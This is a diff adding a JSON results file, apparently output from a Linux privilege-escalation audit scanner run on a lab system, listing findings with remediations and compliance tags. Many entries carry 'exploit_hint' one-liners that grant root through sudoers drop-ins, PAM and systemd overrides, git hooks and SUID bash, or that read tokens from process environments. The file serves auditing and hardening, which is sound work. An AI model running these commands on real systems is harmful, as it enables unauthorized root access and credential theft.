+      "remediation": "chown root:root /etc/doas.conf \u0026\u0026 chmod 0400 /etc/doas.conf",
+      "compliance_tag": "CIS-Linux-5.3.4 / NIST-AC-6"
+    },
+    {
+      "name": "dpkg",
+      "path": "/etc/dpkg/dpkg.cfg.d",
+      "risk_level": "CRITICAL",
+      "is_dangerous": true,
+      "reason": "DPKG hook configuration directory is writable. Adding a post-invoke/pre-invoke directive executes arbitrary commands as root during package installations.",
+      "exploit_hint": "echo 'post-invoke /tmp/payload.sh' \u003e /etc/dpkg/dpkg.cfg.d/00exploit",
+      "is_hook_dir": true,
+      "remediation": "chown root:root /etc/dpkg/dpkg.cfg.d \u0026\u0026 chmod 0755 /etc/dpkg/dpkg.cfg.d",
+      "compliance_tag": "CIS-Linux-1.2.1 / DISA-STIG-V-230260"
+    }
+  ],
+  "session_hijack": [
+    {
+      "path": "/tmp/tmux-1004/default",
+      "target_user": "webadmin",
+      "is_dangerous": true,
+      "reason": "Tmux socket writable — can hijack session of user webadmin",
+      "remediation": "chmod 0700 $(dirname /tmp/tmux-1004/default) \u0026\u0026 chmod 0600 /tmp/tmux-1004/default",
+      "compliance_tag": "CIS-Linux-5.4.1 / NIST-AC-3"
+    }
+  ],
+  "polkit_rules": [
+    {
+      "file_path": "/etc/polkit-1/rules.d/50-lab.rules",
+      "action": "org.freedesktop.policykit.exec",
+      "authorized": "Any User",
+      "is_dangerous": true,
+      "reason": "CRITICAL: Unconditional root/action authorization granted to any user for: org.freedesktop.policykit.exec",
+      "remediation": "chmod 0644 /etc/polkit-1/rules.d/50-lab.rules \u0026\u0026 replace polkit.Result.YES with polkit.Result.AUTH_ADMIN",
+      "compliance_tag": "CIS-Linux-5.3.5 / NIST-AC-6"
+    }
+  ],
+  "history_secrets": [
+    {
+      "user": "dba",
+      "history_file": "/home/dba/.bash_history",
+      "line_number": 1,
+      "command": "mysql -u root -p'Sup********' -h db.production.internal",
+      "risk_level": "CRITICAL",
+      "reason": "Discovered credentials passed as CLI argument in shell history",
+      "remediation": "history -d 1 (or clear history via 'history -c \u0026\u0026 rm /home/dba/.bash_history')",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5"
+    },
+    {
+      "user": "dba",
+      "history_file": "/home/dba/.bash_history",
+      "line_number": 3,
+      "command": "mysqldump -u admin -p'DbD********' enterprise_db \u003e /tmp/backup.sql",
+      "risk_level": "CRITICAL",
+      "reason": "Discovered credentials passed as CLI argument in shell history",
+      "remediation": "history -d 3 (or clear history via 'history -c \u0026\u0026 rm /home/dba/.bash_history')",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5"
+    },
+    {
+      "user": "developer",
+      "history_file": "/home/developer/.bash_history",
+      "line_number": 2,
+      "command": "curl -H \"Authorization: Bearer ghp********\" https://api.github.internal/user",
+      "risk_level": "CRITICAL",
+      "reason": "Discovered HTTP Bearer Token in shell history",
+      "remediation": "history -d 2 (or clear history via 'history -c \u0026\u0026 rm /home/developer/.bash_history')",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5"
+    },
+    {
+      "user": "developer",
+      "history_file": "/home/developer/.bash_history",
+      "line_number": 3,
+      "command": "npm login --registry=https://npm.internal --password='Npm********'",
+      "risk_level": "CRITICAL",
+      "reason": "Discovered hardcoded password or credential assignment in shell history",
+      "remediation": "history -d 3 (or clear history via 'history -c \u0026\u0026 rm /home/developer/.bash_history')",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5"
+    },
+    {
+      "user": "devops",
+      "history_file": "/home/devops/.bash_history",
+      "line_number": 2,
+      "command": "sshpass -p 'Dev********' ssh admin@cluster.internal",
+      "risk_level": "CRITICAL",
+      "reason": "Discovered credentials passed as CLI argument in shell history",
+      "remediation": "history -d 2 (or clear history via 'history -c \u0026\u0026 rm /home/devops/.bash_history')",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5"
+    },
+    {
+      "user": "tester",
+      "history_file": "/home/tester/.bash_history",
+      "line_number": 2,
+      "command": "mysql -u dbuser -p'Sec********' -h 127.0.0.1",
+      "risk_level": "CRITICAL",
+      "reason": "Discovered credentials passed as CLI argument in shell history",
+      "remediation": "history -d 2 (or clear history via 'history -c \u0026\u0026 rm /home/tester/.bash_history')",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5"
+    },
+    {
+      "user": "webadmin",
+      "history_file": "/home/webadmin/.bash_history",
+      "line_number": 2,
+      "command": "mysql -u wp_user -p'Wor********' wordpress_live",
+      "risk_level": "CRITICAL",
+      "reason": "Discovered credentials passed as CLI argument in shell history",
+      "remediation": "history -d 2 (or clear history via 'history -c \u0026\u0026 rm /home/webadmin/.bash_history')",
+      "compliance_tag": "CIS-Linux-5.4.3 / NIST-IA-5"
+    }
+  ],
+  "logrotate": [
+    {
+      "config_path": "/etc/logrotate.d/lab_app",
+      "is_writable": false,
+      "postrotate_paths": [
+        "/opt/lab/postrotate_hook.sh"
+      ],
+      "risk_level": "HIGH",
+      "reason": "Logrotate config '/etc/logrotate.d/lab_app' references writable postrotate script(s): /opt/lab/postrotate_hook.sh — modifying them causes code execution as root during log rotation.",
+      "remediation": "chown root:root /opt/lab/postrotate_hook.sh \u0026\u0026 chmod 0755 /opt/lab/postrotate_hook.sh",
+      "compliance_tag": "CIS-Linux-4.2.1 / NIST-SI-7"
+    }
+  ],
+  "env_file_results": [
+    {
+      "service_file": "/etc/systemd/system/lab-dummy.service",
+      "service_name": "lab-dummy",
+      "env_file_path": "/etc/default/lab_service",
+      "is_writable": true,
+      "injection_type": "PATH",
+      "risk_level": "HIGH",
+      "reason": "EnvironmentFile '/etc/default/lab_service' referenced by systemd service '/etc/systemd/system/lab-dummy.service' is writable by the current user. The file already contains PATH= — modify it to prepend a writable directory with a malicious binary that executes as root on service restart. (Note: /etc/default/ files are sometimes intentionally writable as user-override configs — verify this is unintentional.)",
+      "remediation": "chown root:root /etc/default/lab_service \u0026\u0026 chmod 0640 /etc/default/lab_service",
+      "compliance_tag": "CIS-Linux-5.1.9 / NIST-CM-6"
+    }
+  ],
+  "pam_results": [
+    {
+      "path": "/etc/pam.d/lab_test_auth",
+      "type": "pam_config_writable",
+      "risk_level": "CRITICAL",
+      "reason": "PAM configuration file is writable by current user (authentication bypass vector)",
+      "exploit_hint": "echo 'auth sufficient pam_permit.so' \u003e\u003e /etc/pam.d/lab_test_auth",
+      "remediation": "chown root:root /etc/pam.d/lab_test_auth \u0026\u0026 chmod 0644 /etc/pam.d/lab_test_auth",
+      "compliance_tag": "CIS-Linux-5.3.3 / DISA-STIG-V-230360",
+      "is_dangerous": true
+    },
+    {
+      "path": "/opt/lab/pam_helper.sh",
+      "type": "pam_exec_writable",
+      "risk_level": "CRITICAL",
+      "reason": "Script executed by pam_exec in lab_test_auth is writable",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/lab/pam_helper.sh",
+      "remediation": "chown root:root /opt/lab/pam_helper.sh \u0026\u0026 chmod 0700 /opt/lab/pam_helper.sh",
+      "compliance_tag": "CIS-Linux-5.3.3 / NIST-IA-2",
+      "is_dangerous": true
+    }
+  ],
+  "sysctl_results": [
+    {
+      "key": "/proc/kcore",
+      "current_value": "writable",
+      "expected_val": "no-access",
+      "risk_level": "HIGH",
+      "reason": "Kernel core memory dump '/proc/kcore' is writable by current user — permits direct raw kernel/physical memory manipulation",
+      "exploit_hint": "Direct /proc/kcore access allows arbitrary kernel memory inspection/modification",
+      "remediation": "chmod 0600 /proc/kcore \u0026\u0026 chown root:root /proc/kcore",
+      "compliance_tag": "CIS-Linux-1.5.3 / DISA-STIG-V-230375",
+      "is_dangerous": true
+    },
+    {
+      "key": "kernel.kptr_restrict",
+      "current_value": "0",
+      "expected_val": "1 or 2",
+      "risk_level": "MEDIUM",
+      "reason": "Kernel pointers exposed in /proc — aids kernel exploit ROP/payload alignment",
+      "exploit_hint": "Recommended baseline: 1 or 2 (current: 0). Fix: sysctl -w kernel.kptr_restrict=2",
+      "remediation": "sysctl -w kernel.kptr_restrict=1",
+      "compliance_tag": "CIS-Linux-1.5.2 / NIST-SI-16",
+      "is_dangerous": true
+    },
+    {
+      "key": "kernel.yama.ptrace_scope",
+      "current_value": "0",
+      "expected_val": "1 or 2 or 3",
+      "risk_level": "CRITICAL",
+      "reason": "Ptrace scope unrestricted (0) — unprivileged processes can inject memory into same-UID processes",
+      "exploit_hint": "Recommended baseline: 1 or 2 or 3 (current: 0). Fix: sysctl -w kernel.yama.ptrace_scope=1",
+      "remediation": "sysctl -w kernel.yama.ptrace_scope=1",
+      "compliance_tag": "CIS-Linux-1.5.2 / NIST-SI-16",
+      "is_dangerous": true
+    }
+  ],
+  "systemd_overrides": [
+    {
+      "path": "/etc/systemd/system/cron.service.d",
+      "service_name": "cron",
+      "type": "systemd_override_dir_writable",
+      "risk_level": "CRITICAL",
+      "reason": "Systemd override directory '/etc/systemd/system/cron.service.d' for service 'cron' is writable by current user",
+      "exploit_hint": "echo -e '[Service]\\nExecStart=/tmp/rootbash\\n' \u003e /etc/systemd/system/cron.service.d/evil.conf \u0026\u0026 systemctl daemon-reload",
+      "remediation": "chown root:root /etc/systemd/system/cron.service.d \u0026\u0026 chmod 0755 /etc/systemd/system/cron.service.d \u0026\u0026 systemctl daemon-reload",
+      "compliance_tag": "CIS-Linux-5.1.9 / NIST-CM-6",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/systemd/system/cron.service.d/10-custom.conf",
+      "service_name": "cron",
+      "type": "systemd_override_conf_writable",
+      "risk_level": "CRITICAL",
+      "reason": "Systemd drop-in override file '/etc/systemd/system/cron.service.d/10-custom.conf' (service 'cron') is writable by current user",
+      "exploit_hint": "echo -e '[Service]\\nExecStart=/tmp/rootshell\\n' \u003e\u003e /etc/systemd/system/cron.service.d/10-custom.conf \u0026\u0026 systemctl daemon-reload",
+      "remediation": "chown root:root /etc/systemd/system/cron.service.d/10-custom.conf \u0026\u0026 chmod 0644 /etc/systemd/system/cron.service.d/10-custom.conf \u0026\u0026 systemctl daemon-reload",
+      "compliance_tag": "CIS-Linux-5.1.9 / NIST-CM-6",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/systemd/system/lab-dummy.service.d",
+      "service_name": "lab-dummy",
+      "type": "systemd_override_dir_writable",
+      "risk_level": "CRITICAL",
+      "reason": "Systemd override directory '/etc/systemd/system/lab-dummy.service.d' for service 'lab-dummy' is writable by current user",
+      "exploit_hint": "echo -e '[Service]\\nExecStart=/tmp/rootbash\\n' \u003e /etc/systemd/system/lab-dummy.service.d/evil.conf \u0026\u0026 systemctl daemon-reload",
+      "remediation": "chown root:root /etc/systemd/system/lab-dummy.service.d \u0026\u0026 chmod 0755 /etc/systemd/system/lab-dummy.service.d \u0026\u0026 systemctl daemon-reload",
+      "compliance_tag": "CIS-Linux-5.1.9 / NIST-CM-6",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/systemd/system/lab-dummy.service.d/override.conf",
+      "service_name": "lab-dummy",
+      "type": "systemd_override_conf_writable",
+      "risk_level": "CRITICAL",
+      "reason": "Systemd drop-in override file '/etc/systemd/system/lab-dummy.service.d/override.conf' (service 'lab-dummy') is writable by current user",
+      "exploit_hint": "echo -e '[Service]\\nExecStart=/tmp/rootshell\\n' \u003e\u003e /etc/systemd/system/lab-dummy.service.d/override.conf \u0026\u0026 systemctl daemon-reload",
+      "remediation": "chown root:root /etc/systemd/system/lab-dummy.service.d/override.conf \u0026\u0026 chmod 0644 /etc/systemd/system/lab-dummy.service.d/override.conf \u0026\u0026 systemctl daemon-reload",
+      "compliance_tag": "CIS-Linux-5.1.9 / NIST-CM-6",
+      "is_dangerous": true
+    },
+    {
+      "path": "/opt/lab/backup.sh",
+      "service_name": "lab-dummy",
+      "type": "systemd_override_exec_writable",
+      "risk_level": "CRITICAL",
+      "reason": "Executable '/opt/lab/backup.sh' referenced in systemd override '/etc/systemd/system/lab-dummy.service.d/override.conf' is writable by current user",
+      "exploit_hint": "Overwrite '/opt/lab/backup.sh' with payload -\u003e root execution on service 'lab-dummy' start",
+      "remediation": "chown root:root /opt/lab/backup.sh \u0026\u0026 chmod 0755 /opt/lab/backup.sh",
+      "compliance_tag": "CIS-Linux-5.1.9 / NIST-SI-7",
+      "is_dangerous": true
+    },
+    {
+      "path": "/opt/lab/cron_override.sh",
+      "service_name": "cron",
+      "type": "systemd_override_exec_writable",
+      "risk_level": "CRITICAL",
+      "reason": "Executable '/opt/lab/cron_override.sh' referenced in systemd override '/etc/systemd/system/cron.service.d/10-custom.conf' is writable by current user",
+      "exploit_hint": "Overwrite '/opt/lab/cron_override.sh' with payload -\u003e root execution on service 'cron' start",
+      "remediation": "chown root:root /opt/lab/cron_override.sh \u0026\u0026 chmod 0755 /opt/lab/cron_override.sh",
+      "compliance_tag": "CIS-Linux-5.1.9 / NIST-SI-7",
+      "is_dangerous": true
+    }
+  ],
+  "subuid_results": [
+    {
+      "type": "subgid_allocation",
+      "target_user": "developer",
+      "start_id": 165536,
+      "count": 65536,
+      "risk_level": "INFO",
+      "reason": "Allocated subgid range 165536-231071 (65536 IDs) in /etc/subgid",
+      "compliance_tag": "CIS-Linux-1.5.3 / NIST-AC-6",
+      "is_dangerous": false
+    },
+    {
+      "type": "subgid_allocation",
+      "target_user": "tester",
+      "start_id": 100000,
+      "count": 65536,
+      "risk_level": "MEDIUM",
+      "reason": "Current user 'tester' possesses subgid range allocation (65536 IDs starting at 100000) — enables rootless container mapping",
+      "exploit_hint": "unshare -U -m -r  # Map UID 0 inside user namespace using subuid range in /etc/subgid",
+      "remediation": "Remove user 'tester' from /etc/subgid if unprivileged user namespace access is not required",
+      "compliance_tag": "CIS-Linux-1.5.3 / NIST-AC-6",
+      "is_dangerous": true
+    },
+    {
+      "type": "subuid_allocation",
+      "target_user": "developer",
+      "start_id": 165536,
+      "count": 65536,
+      "risk_level": "INFO",
+      "reason": "Allocated subuid range 165536-231071 (65536 IDs) in /etc/subuid",
+      "compliance_tag": "CIS-Linux-1.5.3 / NIST-AC-6",
+      "is_dangerous": false
+    },
+    {
+      "type": "subuid_allocation",
+      "target_user": "tester",
+      "start_id": 100000,
+      "count": 65536,
+      "risk_level": "MEDIUM",
+      "reason": "Current user 'tester' possesses subuid range allocation (65536 IDs starting at 100000) — enables rootless container mapping",
+      "exploit_hint": "unshare -U -m -r  # Map UID 0 inside user namespace using subuid range in /etc/subuid",
+      "remediation": "Remove user 'tester' from /etc/subuid if unprivileged user namespace access is not required",
+      "compliance_tag": "CIS-Linux-1.5.3 / NIST-AC-6",
+      "is_dangerous": true
+    },
+    {
+      "type": "userns_max_allowed",
+      "target_user": "all",
+      "start_id": 0,
+      "count": 62046,
+      "risk_level": "INFO",
+      "reason": "User namespaces allowed (max_user_namespaces=62046)",
+      "remediation": "sysctl -w user.max_user_namespaces=0",
+      "compliance_tag": "CIS-Linux-1.5.3 / NIST-SC-7",
+      "is_dangerous": false
+    },
+    {
+      "type": "userns_unprivileged_enabled",
+      "target_user": "all",
+      "start_id": 0,
+      "count": 0,
+      "risk_level": "MEDIUM",
+      "reason": "Unprivileged user namespaces enabled (kernel.unprivileged_userns_clone=1) — expands kernel attack surface for namespace-based LPEs",
+      "exploit_hint": "sysctl -w kernel.unprivileged_userns_clone=0",
+      "remediation": "sysctl -w kernel.unprivileged_userns_clone=0",
+      "compliance_tag": "CIS-Linux-1.5.3 / NIST-SC-7",
+      "is_dangerous": true
+    }
+  ],
+  "proc_env_results": [
+    {
+      "pid": 0,
+      "process_name": "python3 -c import time; time.sleep(86400)",
+      "key": "DB_PASSWORD",
+      "value_sample": "Test********",
+      "risk_level": "CRITICAL",
+      "reason": "Process 'python3 -c import time; time.sleep(86400)' (PID 18) exposes sensitive environment variable 'DB_PASSWORD' in /proc/\u003cPID\u003e/environ",
+      "exploit_hint": "cat /proc/\u003cPID\u003e/environ | tr '\\0' '\\n' | grep DB_PASSWORD",
+      "remediation": "mount -o remount,hidepid=2 /proc (and avoid passing credentials in env variables)",
+      "compliance_tag": "NIST-SC-28 / DISA-STIG-V-230420",
+      "is_dangerous": true
+    },
+    {
+      "pid": 0,
+      "process_name": "python3 -c import time; time.sleep(86400)",
+      "key": "GITHUB_TOKEN",
+      "value_sample": "ghp_********",
+      "risk_level": "CRITICAL",
+      "reason": "Process 'python3 -c import time; time.sleep(86400)' (PID 18) exposes sensitive environment variable 'GITHUB_TOKEN' in /proc/\u003cPID\u003e/environ",
+      "exploit_hint": "cat /proc/\u003cPID\u003e/environ | tr '\\0' '\\n' | grep GITHUB_TOKEN",
+      "remediation": "mount -o remount,hidepid=2 /proc (and avoid passing credentials in env variables)",
+      "compliance_tag": "NIST-SC-28 / DISA-STIG-V-230420",
+      "is_dangerous": true
+    },
+    {
+      "pid": 0,
+      "process_name": "python3 -c import time; time.sleep(86400)",
+      "key": "VAULT_TOKEN",
+      "value_sample": "s.mo********",
+      "risk_level": "CRITICAL",
+      "reason": "Process 'python3 -c import time; time.sleep(86400)' (PID 18) exposes sensitive environment variable 'VAULT_TOKEN' in /proc/\u003cPID\u003e/environ",
+      "exploit_hint": "cat /proc/\u003cPID\u003e/environ | tr '\\0' '\\n' | grep VAULT_TOKEN",
+      "remediation": "mount -o remount,hidepid=2 /proc (and avoid passing credentials in env variables)",
+      "compliance_tag": "NIST-SC-28 / DISA-STIG-V-230420",
+      "is_dangerous": true
+    }
+  ],
+  "ld_nss_results": [
+    {
+      "path": "/opt/lab/libs",
+      "risk_level": "CRITICAL",
+      "reason": "Dynamic linker search directory '/opt/lab/libs' is writable by current user — planting a malicious shared library (.so) hijacks privileged binaries",
+      "exploit_hint": "Place a malicious compiled shared object (e.g. libc.so.6 or libssl.so) in /opt/lab/libs",
+      "remediation": "chown root:root /opt/lab/libs \u0026\u0026 chmod 0755 /opt/lab/libs \u0026\u0026 ldconfig",
+      "compliance_tag": "CIS-Linux-5.4.2 / NIST-SI-7",
+      "is_dangerous": true
+    }
+  ],
+  "modprobe_results": [
+    {
+      "path": "/opt/lab/mod_hook.sh",
+      "directive": "install dummy_net /opt/lab/mod_hook.sh",
+      "risk_level": "CRITICAL",
+      "reason": "Modprobe install command target '/opt/lab/mod_hook.sh' (referenced in /etc/modprobe.d/lab_hook.conf) is writable by current user",
+      "exploit_hint": "Modify '/opt/lab/mod_hook.sh' to insert your root payload",
+      "remediation": "chown root:root /opt/lab/mod_hook.sh \u0026\u0026 chmod 0755 /opt/lab/mod_hook.sh",
+      "compliance_tag": "CIS-Linux-1.1.1 / NIST-SI-7",
+      "is_dangerous": true
+    }
+  ],
+  "cloud_meta_results": [
+    {
+      "provider": "Kubernetes",
+      "path": "/var/run/secrets/kubernetes.io/serviceaccount/token",
+      "risk_level": "CRITICAL",
+      "reason": "Kubernetes in-cluster ServiceAccount token is mounted and readable — permits cluster API interaction via kubectl or curl",
+      "token_snippet": "eyJhbGciOiJSUzI1NiIsImtpZCI6Ik...",
+      "exploit_hint": "curl -k -H 'Authorization: Bearer eyJhbGciOiJSUzI1NiIsImtpZCI6Ik...' https://$KUBERNETES_SERVICE_HOST:$KUBERNETES_SERVICE_PORT/api/v1/namespaces/default/pods",
+      "remediation": "Set 'automountServiceAccountToken: false' in pod spec if cluster API access is not required",
+      "compliance_tag": "CIS-K8s-5.1.6 / NIST-AC-6",
+      "is_dangerous": true
+    }
+  ],
+  "sudo_tokens": [
+    {
+      "vector": "Writable /etc/sudoers.d Directory",
+      "path": "/etc/sudoers.d",
+      "risk_level": "CRITICAL",
+      "is_dangerous": true,
+      "reason": "The /etc/sudoers.d directory is writable — dropping a new sudoers file grants instant passwordless root",
+      "exploit_hint": "echo 'tester ALL=(ALL) NOPASSWD:ALL' \u003e /etc/sudoers.d/99-pwn \u0026\u0026 sudo -l",
+      "remediation": "chown root:root /etc/sudoers.d \u0026\u0026 chmod 0750 /etc/sudoers.d",
+      "compliance_tag": "CIS-Linux-5.3.1 / NIST-AC-6"
+    }
+  ],
+  "sudoers_dropin": [
+    {
+      "path": "/etc/sudoers.d",
+      "risk_level": "CRITICAL",
+      "reason": "Directory '/etc/sudoers.d' is writable by current user — unprivileged user can drop custom sudoers rules granting passwordless root access",
+      "exploit_hint": "echo \"tester ALL=(ALL) NOPASSWD: ALL\" \u003e /etc/sudoers.d/99-pwned \u0026\u0026 sudo -i",
+      "remediation": "chown root:root /etc/sudoers.d \u0026\u0026 chmod 0750 /etc/sudoers.d",
+      "compliance_tag": "CIS-Linux-5.3.4 / DISA-STIG-V-230355",
+      "is_dangerous": true
+    },
+    {
+      "path": "/etc/sudoers.d/custom_app_rules",
+      "risk_level": "CRITICAL",
+      "reason": "Sudoers drop-in file '/etc/sudoers.d/custom_app_rules' is writable by current user — rules can be appended/modified to grant passwordless root",
+      "exploit_hint": "echo \"tester ALL=(ALL) NOPASSWD: ALL\" \u003e\u003e /etc/sudoers.d/custom_app_rules \u0026\u0026 sudo -i",
+      "remediation": "chown root:root /etc/sudoers.d/custom_app_rules \u0026\u0026 chmod 0440 /etc/sudoers.d/custom_app_rules",
+      "compliance_tag": "CIS-Linux-5.3.4 / DISA-STIG-V-230355",
+      "is_dangerous": true
+    }
+  ],
+  "shell_rc": [
+    {
+      "path": "/etc/environment",
+      "risk_level": "HIGH",
+      "reason": "System-wide /etc/environment file is writable — can inject malicious environment variables (e.g., PATH manipulation or LD_PRELOAD) during login",
+      "exploit_hint": "echo 'PATH=/tmp/evil:$PATH' \u003e\u003e /etc/environment",
+      "remediation": "chown root:root /etc/environment \u0026\u0026 chmod 0644 /etc/environment",
+      "compliance_tag": "CIS-Linux-5.4.4 / DISA-STIG-V-230356",
+      "is_dangerous": true
+    }
+  ],
+  "fstab": [
+    {
+      "device": "/dev/sdb1",
+      "mount_point": "/mnt/lab_usb",
+      "fs_type": "ext4",
+      "options": "user,exec",
+      "risk_level": "CRITICAL",
+      "reason": "Partition '/mnt/lab_usb' permits unprivileged user mounting WITHOUT 'nosuid' — attacker can mount custom image containing SUID root shell",
+      "exploit_hint": "Prepare disk image with SUID bash, mount to /mnt/lab_usb, execute root shell",
+      "remediation": "Add 'nosuid,nodev,noexec' to options in /etc/fstab for /mnt/lab_usb",
+      "compliance_tag": "CIS-Linux-1.1.2 - 1.1.8",
+      "is_dangerous": true
+    }
+  ],
+  "snap_audit": [
+    {
+      "path": "/snap/mockapp/current/meta/snap.yaml",
+      "binary": "mockapp",
+      "version": "",
+      "risk_level": "MEDIUM",
+      "reason": "Snap package 'mockapp' is configured with 'confinement: devmode' — runs with full host system access and bypasses AppArmor sandboxing",
+      "remediation": "Reinstall snap 'mockapp' in strict mode: snap refresh mockapp --jailmode",
+      "compliance_tag": "AppArmor-Snap-Confinement",
+      "is_dangerous": false
+    }
+  ],
+  "git_hooks": [
+    {
+      "repo_path": "/opt/deploy_repo",
+      "hook_path": "/opt/deploy_repo/.git/hooks",
+      "hook_name": "(directory)",
+      "owner_uid": 0,
+      "risk_level": "HIGH",
+      "reason": "Shared Git repository at '/opt/deploy_repo' is owned by UID 0 but has a writable hooks directory — attacker can create post-merge or pre-commit hooks that execute as owner during git operations",
+      "exploit_hint": "echo '#!/bin/sh\nchmod +s /bin/bash' \u003e /opt/deploy_repo/.git/hooks/post-merge \u0026\u0026 chmod +x /opt/deploy_repo/.git/hooks/post-merge",
+      "remediation": "chown -R root:root /opt/deploy_repo/.git/hooks \u0026\u0026 chmod 0755 /opt/deploy_repo/.git/hooks",
+      "compliance_tag": "DevOps-Git-Integrity",
+      "is_dangerous": true
+    },
+    {
+      "repo_path": "/opt/deploy_repo",
+      "hook_path": "/opt/deploy_repo/.git/hooks/post-merge",
+      "hook_name": "post-merge",
+      "owner_uid": 0,
+      "risk_level": "CRITICAL",
+      "reason": "Git hook script '/opt/deploy_repo/.git/hooks/post-merge' in repository owned by UID 0 is writable by current user — arbitrary command execution when repository owner performs git commands",
+      "exploit_hint": "echo 'chmod +s /bin/bash' \u003e\u003e /opt/deploy_repo/.git/hooks/post-merge",
+      "remediation": "chown root:root /opt/deploy_repo/.git/hooks/post-merge \u0026\u0026 chmod 0755 /opt/deploy_repo/.git/hooks/post-merge",
+      "compliance_tag": "DevOps-Git-Integrity",
+      "is_dangerous": true
+    }
+  ],
+  "xinetd": [
+    {
+      "config_file": "/etc/xinetd.d/lab_svc",
+      "service_name": "lab_svc",
+      "server_binary": "/opt/lab/bin/xinetd_server",
+      "risk_level": "CRITICAL",
+      "reason": "Target server binary '/opt/lab/bin/xinetd_server' configured in xinetd service 'lab_svc' is writable by current user — replacing binary achieves root execution upon service trigger",
+      "exploit_hint": "cp /tmp/rootshell /opt/lab/bin/xinetd_server",
+      "remediation": "chown root:root /opt/lab/bin/xinetd_server \u0026\u0026 chmod 0755 /opt/lab/bin/xinetd_server",
+      "compliance_tag": "Legacy-Service-Hijack",
+      "is_dangerous": true
+    },
+    {
+      "config_file": "/etc/xinetd.d/lab_svc",
+      "service_name": "lab_svc",
+      "server_binary": "/opt/lab/bin/xinetd_server",
+      "risk_level": "CRITICAL",
+      "reason": "xinetd service configuration file '/etc/xinetd.d/lab_svc' is writable by current user — attacker can modify 'server' directive to execute arbitrary root commands on network connection",
+      "exploit_hint": "sed -i 's|server.*|server = /tmp/rootshell|' /etc/xinetd.d/lab_svc",
+      "remediation": "chown root:root /etc/xinetd.d/lab_svc \u0026\u0026 chmod 0644 /etc/xinetd.d/lab_svc",
+      "compliance_tag": "Legacy-Service-Hijack",
+      "is_dangerous": true
+    }
+  ]
+}
